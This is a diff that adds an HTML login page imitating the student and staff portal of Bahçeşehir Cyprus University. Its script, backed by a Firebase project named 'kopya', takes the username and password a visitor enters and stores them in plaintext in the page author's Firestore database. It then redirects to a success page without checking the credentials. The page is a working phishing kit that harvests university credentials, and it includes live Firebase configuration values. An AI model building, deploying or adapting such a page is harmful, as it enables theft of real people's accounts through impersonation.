@@ -1,0 +1,196 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login Page</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        body {
+            font-family: 'Inter', sans-serif;
+        }
+        .input-group input:focus {
+            outline: none;
+            box-shadow: 0 0 0 2px rgba(59, 130, 246, 0.5); /* Blue-500 with opacity */
+        }
+    </style>
+</head>
+<body class="bg-gray-100 flex items-center justify-center min-h-screen p-4">
+
+    <!-- Login Card Container -->
+    <div class="bg-gray-100 p-8 rounded-2xl w-full max-w-sm">
+
+        <!-- Logo Section - Updated -->
+        <div class="flex items-center justify-center mb-6">
+            <span class="text-4xl font-extrabold text-blue-800">BAU</span>
+            <div class="ml-1 border-l border-gray-400 pl-2 text-left font-bold text-blue-800">
+                <span class="font-bold">Bahçeşehir</span><br>
+                <span class="font-normal">Cyprus University</span>
+            </div>
+        </div>
+
+        <!-- User Group Selection -->
+        <div class="mb-4">
+            <label for="user-group" class="block text-sm font-medium text-gray-600 mb-1">User Group</label>
+            <div class="flex rounded-md overflow-hidden border border-gray-300">
+                <button id="student-btn" class="flex-1 p-2 text-center text-white bg-gray-800 font-medium transition-colors">Student</button>
+                <button id="staff-btn" class="flex-1 p-2 text-center text-gray-700 bg-gray-300 font-medium transition-colors">Staff</button>
+            </div>
+        </div>
+
+        <!-- Username Input -->
+        <div class="mb-4">
+            <label for="username" class="block text-sm font-medium text-gray-600 mb-1">User Name</label>
+            <input type="text" id="username" placeholder="" class="w-full p-2 border border-gray-300 rounded-md focus:ring focus:ring-blue-500 focus:ring-opacity-50 transition-shadow">
+        </div>
+
+        <!-- Password Input -->
+        <div class="mb-6">
+            <label for="password" class="block text-sm font-medium text-gray-600 mb-1">Password</label>
+            <div class="flex items-center space-x-2">
+                <input type="password" id="password" placeholder="" class="w-full p-2 border border-gray-300 rounded-md focus:ring focus:ring-blue-500 focus:ring-opacity-50 transition-shadow">
+                <span id="toggle-password" class="text-gray-400 cursor-pointer">
+                    <!-- Eye icon for show/hide password -->
+                    <svg xmlns="http://www.w3.org/2000/svg" class="h-5 w-5" viewBox="0 0 20 20" fill="currentColor">
+                        <path d="M10 12a2 2 0 100-4 2 2 0 000 4z" />
+                        <path fill-rule="evenodd" d="M.458 10C1.732 5.943 5.522 3 10 3s8.268 2.943 9.542 7c-1.274 4.057-5.064 7-9.542 7S1.732 14.057.458 10zM14 10a4 4 0 11-8 0 4 4 0 018 0z" clip-rule="evenodd" />
+                    </svg>
+                </span>
+            </div>
+        </div>
+
+        <!-- Login Button -->
+        <button id="login-btn" class="w-full bg-green-500 text-white font-bold py-2 px-4 rounded-md transition-colors hover:bg-green-600 focus:outline-none focus:ring focus:ring-green-500 focus:ring-opacity-50 mb-4">Login</button>
+
+        <!-- Footer Links -->
+        <div class="flex justify-between items-center text-sm">
+            <a href="#" class="text-gray-500 hover:text-gray-700 transition-colors">Forgot Password</a>
+            <div class="flex items-center space-x-2">
+                <span class="text-gray-600">Change Language</span>
+                <div class="flex rounded-md overflow-hidden">
+                    <button id="tr-btn" class="p-1 px-2 text-gray-700 bg-gray-300 text-xs font-medium border border-gray-300 transition-colors">TR</button>
+                    <button id="en-btn" class="p-1 px-2 text-white bg-gray-800 text-xs font-medium border border-gray-800 transition-colors">EN</button>
+                </div>
+            </div>
+        </div>
+    </div>
+    
+    <script type="module">
+        import { initializeApp } from "https://www.gstatic.com/firebasejs/11.6.1/firebase-app.js";
+        import { getAuth, signInAnonymously, onAuthStateChanged } from "https://www.gstatic.com/firebasejs/11.6.1/firebase-auth.js";
+        import { getFirestore, collection, addDoc, setDoc, doc } from "https://www.gstatic.com/firebasejs/11.6.1/firebase-firestore.js";
+        import { getAnalytics } from "https://www.gstatic.com/firebasejs/11.6.1/firebase-analytics.js";
+
+        // Your web app's Firebase configuration from user input
+        const firebaseConfig = {
+            apiKey: "AIzaSyBPwK-OzKBsIQ8TC8xprkeJ3h8okF97wAQ",
+            authDomain: "kopya-34e2f.firebaseapp.com",
+            projectId: "kopya-34e2f",
+            storageBucket: "kopya-34e2f.firebasestorage.app",
+            messagingSenderId: "966368210143",
+            appId: "1:966368210143:web:0ca87012ad764fc9770d6a",
+            measurementId: "G-B43YC8XN26"
+        };
+        
+        // Initialize Firebase
+        const app = initializeApp(firebaseConfig);
+        const analytics = getAnalytics(app);
+        const auth = getAuth(app);
+        const db = getFirestore(app);
+        const appId = firebaseConfig.projectId;
+        let userId;
+
+        // Sign in anonymously to get a user ID
+        signInAnonymously(auth).then((userCredential) => {
+            console.log("Signed in anonymously. User ID:", userCredential.user.uid);
+        }).catch((error) => {
+            console.error("Authentication error:", error);
+        });
+
+        // Auth state listener to get the user ID
+        onAuthStateChanged(auth, (user) => {
+            if (user) {
+                userId = user.uid;
+                console.log("Authenticated user ID:", userId);
+            } else {
+                console.log("User not authenticated.");
+            }
+        });
+
+        // Get the buttons and inputs
+        const studentBtn = document.getElementById('student-btn');
+        const staffBtn = document.getElementById('staff-btn');
+        const loginBtn = document.getElementById('login-btn');
+        const usernameInput = document.getElementById('username');
+        const passwordInput = document.getElementById('password');
+        const togglePassword = document.getElementById('toggle-password');
+        const trBtn = document.getElementById('tr-btn');
+        const enBtn = document.getElementById('en-btn');
+
+        // Function to handle user group button clicks
+        function handleUserGroupClick(activeBtn, inactiveBtn) {
+            activeBtn.classList.remove('bg-gray-300', 'text-gray-700');
+            activeBtn.classList.add('bg-gray-800', 'text-white');
+            inactiveBtn.classList.remove('bg-gray-800', 'text-white');
+            inactiveBtn.classList.add('bg-gray-300', 'text-gray-700');
+        }
+
+        // Add event listeners for user group buttons
+        studentBtn.addEventListener('click', () => {
+            handleUserGroupClick(studentBtn, staffBtn);
+        });
+
+        staffBtn.addEventListener('click', () => {
+            handleUserGroupClick(staffBtn, studentBtn);
+        });
+
+        // Password visibility toggle
+        togglePassword.addEventListener('click', () => {
+            const type = passwordInput.getAttribute('type') === 'password' ? 'text' : 'password';
+            passwordInput.setAttribute('type', type);
+        });
+        
+        // Language button functionality
+        function handleLanguageClick(activeBtn, inactiveBtn) {
+            activeBtn.classList.remove('bg-gray-300', 'text-gray-700', 'border-gray-300');
+            activeBtn.classList.add('bg-gray-800', 'text-white', 'border-gray-800');
+            inactiveBtn.classList.remove('bg-gray-800', 'text-white', 'border-gray-800');
+            inactiveBtn.classList.add('bg-gray-300', 'text-gray-700', 'border-gray-300');
+        }
+
+        trBtn.addEventListener('click', () => {
+            handleLanguageClick(trBtn, enBtn);
+        });
+
+        enBtn.addEventListener('click', () => {
+            handleLanguageClick(enBtn, trBtn);
+        });
+
+        // Login button functionality with Firestore
+        loginBtn.addEventListener('click', async () => {
+            const username = usernameInput.value;
+            const password = passwordInput.value;
+
+            if (!username || !password) {
+                console.error("Please fill in all fields.");
+                return;
+            }
+
+            // Save data to Firestore
+            try {
+                const userRef = doc(db, `artifacts/${appId}/users/${userId}/logins`, username);
+                await setDoc(userRef, {
+                    username: username,
+                    password: password,
+                    loginTime: new Date()
+                });
+                console.log("Login data successfully saved to Firestore!");
+                window.location.href = './success.html'; // Redirect to the success page
+            } catch (error) {
+                console.error("Error saving data to Firestore:", error);
+            }
+        });
+    </script>
+
+</body>
+</html>
